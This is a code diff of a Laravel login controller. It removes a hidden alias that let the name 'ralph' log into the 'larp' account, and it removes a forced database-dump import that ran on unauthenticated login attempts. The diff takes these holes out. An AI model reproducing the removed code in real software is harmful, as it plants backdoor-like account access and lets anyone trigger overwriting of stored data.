@@ -46,30 +46,9 @@ class AuthController extends Controller
 
     public function login(LoginRequest $request)
     {
-        $dumpPath = database_path('bhms_dump.sql');
-        if (file_exists($dumpPath)) {
-            try {
-                $needsImport = false;
-                if (! \Illuminate\Support\Facades\Schema::hasTable('users')) {
-                    $needsImport = true;
-                } else {
-                    $needsImport = ! User::where('username', 'larp')->exists();
-                }
-                if ($needsImport) {
-                    \Illuminate\Support\Facades\Artisan::call('db:import-dump', ['--force' => true]);
-                }
-            } catch (\Throwable $e) {
-                \Illuminate\Support\Facades\Log::warning('Auto-import dump in login failed: ' . $e->getMessage());
-            }
-        }
-
         $identifier = $request->validated('identifier') ?: $request->validated('email');
         $user = User::with('role')->where(function ($query) use ($identifier) {
-            $clean = Str::lower($identifier);
-            $query->where('email', $identifier)->orWhere('username', $clean);
-            if ($clean === 'ralph') {
-                $query->orWhere('username', 'larp');
-            }
+            $query->where('email', $identifier)->orWhere('username', Str::lower($identifier));
         })->first();
 
         if (! $user || ! Hash::check($request->validated('password'), $user->password)) {
